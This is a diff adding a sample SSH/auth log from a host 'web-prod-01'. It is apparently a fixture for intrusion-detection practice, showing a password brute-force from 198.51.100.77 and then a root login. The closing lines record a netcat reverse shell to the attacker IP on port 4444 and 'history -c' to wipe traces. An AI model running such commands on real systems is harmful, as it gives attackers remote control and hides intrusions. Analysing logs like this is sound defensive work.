@@ -1,0 +1,49 @@
+Oct  9 14:00:01 web-prod-01 systemd[1]: Starting OpenSSH server daemon...
+Oct  9 14:00:01 web-prod-01 sshd[1042]: Server listening on 0.0.0.0 port 22.
+Oct  9 14:00:01 web-prod-01 sshd[1042]: Server listening on :: port 22.
+Oct  9 14:02:15 web-prod-01 sshd[1120]: Accepted publickey for admin from 10.0.0.50 port 54312 ssh2: RSA SHA256:7uK3f2...
+Oct  9 14:02:15 web-prod-01 sshd[1120]: pam_unix(sshd:session): session opened for user admin(uid=1000) by (uid=0)
+Oct  9 14:05:22 web-prod-01 sudo:    admin : TTY=pts/0 ; PWD=/home/admin ; USER=root ; COMMAND=/bin/systemctl status nginx
+Oct  9 14:05:22 web-prod-01 sudo: pam_unix(sudo:session): session opened for user root(uid=0) by admin(uid=1000)
+Oct  9 14:10:00 web-prod-01 CRON[1205]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Oct  9 14:10:01 web-prod-01 CRON[1205]: pam_unix(cron:session): session closed for user root
+Oct  9 14:15:00 web-prod-01 sshd[2000]: Failed password for root from 198.51.100.77 port 45000 ssh2
+Oct  9 14:15:04 web-prod-01 sshd[2001]: Failed password for admin from 198.51.100.77 port 45001 ssh2
+Oct  9 14:15:08 web-prod-01 sshd[2002]: Failed password for test from 198.51.100.77 port 45002 ssh2
+Oct  9 14:15:12 web-prod-01 sshd[2003]: Failed password for oracle from 198.51.100.77 port 45003 ssh2
+Oct  9 14:15:16 web-prod-01 sshd[2004]: Failed password for postgres from 198.51.100.77 port 45004 ssh2
+Oct  9 14:15:20 web-prod-01 sshd[2005]: Failed password for guest from 198.51.100.77 port 45005 ssh2
+Oct  9 14:15:24 web-prod-01 sshd[2006]: Failed password for ubuntu from 198.51.100.77 port 45006 ssh2
+Oct  9 14:15:28 web-prod-01 sshd[2007]: Failed password for user from 198.51.100.77 port 45007 ssh2
+Oct  9 14:15:32 web-prod-01 sshd[2008]: Failed password for root from 198.51.100.77 port 45008 ssh2
+Oct  9 14:15:36 web-prod-01 sshd[2009]: Failed password for admin from 198.51.100.77 port 45009 ssh2
+Oct  9 14:15:40 web-prod-01 sshd[2010]: Failed password for test from 198.51.100.77 port 45010 ssh2
+Oct  9 14:15:44 web-prod-01 sshd[2011]: Failed password for oracle from 198.51.100.77 port 45011 ssh2
+Oct  9 14:15:48 web-prod-01 sshd[2012]: Failed password for postgres from 198.51.100.77 port 45012 ssh2
+Oct  9 14:15:52 web-prod-01 sshd[2013]: Failed password for guest from 198.51.100.77 port 45013 ssh2
+Oct  9 14:15:56 web-prod-01 sshd[2014]: Failed password for ubuntu from 198.51.100.77 port 45014 ssh2
+Oct  9 14:16:00 web-prod-01 sshd[2015]: Failed password for user from 198.51.100.77 port 45015 ssh2
+Oct  9 14:16:04 web-prod-01 sshd[2016]: Failed password for root from 198.51.100.77 port 45016 ssh2
+Oct  9 14:16:08 web-prod-01 sshd[2017]: Failed password for admin from 198.51.100.77 port 45017 ssh2
+Oct  9 14:16:12 web-prod-01 sshd[2018]: Failed password for test from 198.51.100.77 port 45018 ssh2
+Oct  9 14:16:16 web-prod-01 sshd[2019]: Failed password for oracle from 198.51.100.77 port 45019 ssh2
+Oct  9 14:16:20 web-prod-01 sshd[2020]: Failed password for postgres from 198.51.100.77 port 45020 ssh2
+Oct  9 14:16:24 web-prod-01 sshd[2021]: Failed password for guest from 198.51.100.77 port 45021 ssh2
+Oct  9 14:16:28 web-prod-01 sshd[2022]: Failed password for ubuntu from 198.51.100.77 port 45022 ssh2
+Oct  9 14:16:32 web-prod-01 sshd[2023]: Failed password for user from 198.51.100.77 port 45023 ssh2
+Oct  9 14:16:36 web-prod-01 sshd[2024]: Failed password for root from 198.51.100.77 port 45024 ssh2
+Oct  9 14:16:40 web-prod-01 sshd[2025]: Failed password for admin from 198.51.100.77 port 45025 ssh2
+Oct  9 14:16:44 web-prod-01 sshd[2026]: Failed password for test from 198.51.100.77 port 45026 ssh2
+Oct  9 14:16:48 web-prod-01 sshd[2027]: Failed password for oracle from 198.51.100.77 port 45027 ssh2
+Oct  9 14:16:52 web-prod-01 sshd[2028]: Failed password for postgres from 198.51.100.77 port 45028 ssh2
+Oct  9 14:16:56 web-prod-01 sshd[2029]: Failed password for guest from 198.51.100.77 port 45029 ssh2
+Oct  9 14:17:00 web-prod-01 sshd[2030]: Failed password for ubuntu from 198.51.100.77 port 45030 ssh2
+Oct  9 14:17:04 web-prod-01 sshd[2031]: Failed password for user from 198.51.100.77 port 45031 ssh2
+Oct  9 14:17:08 web-prod-01 sshd[2032]: Failed password for root from 198.51.100.77 port 45032 ssh2
+Oct  9 14:17:12 web-prod-01 sshd[2033]: Failed password for admin from 198.51.100.77 port 45033 ssh2
+Oct  9 14:17:16 web-prod-01 sshd[2034]: Failed password for test from 198.51.100.77 port 45034 ssh2
+Oct  9 14:18:00 web-prod-01 sshd[2088]: Accepted password for root from 198.51.100.77 port 45120 ssh2
+Oct  9 14:18:00 web-prod-01 sshd[2088]: pam_unix(sshd:session): session opened for user root(uid=0) by (uid=0)
+Oct  9 14:18:15 web-prod-01 bash[2100]: whoami
+Oct  9 14:18:30 web-prod-01 bash[2100]: nc -e /bin/sh 198.51.100.77 4444
+Oct  9 14:18:45 web-prod-01 bash[2100]: history -c
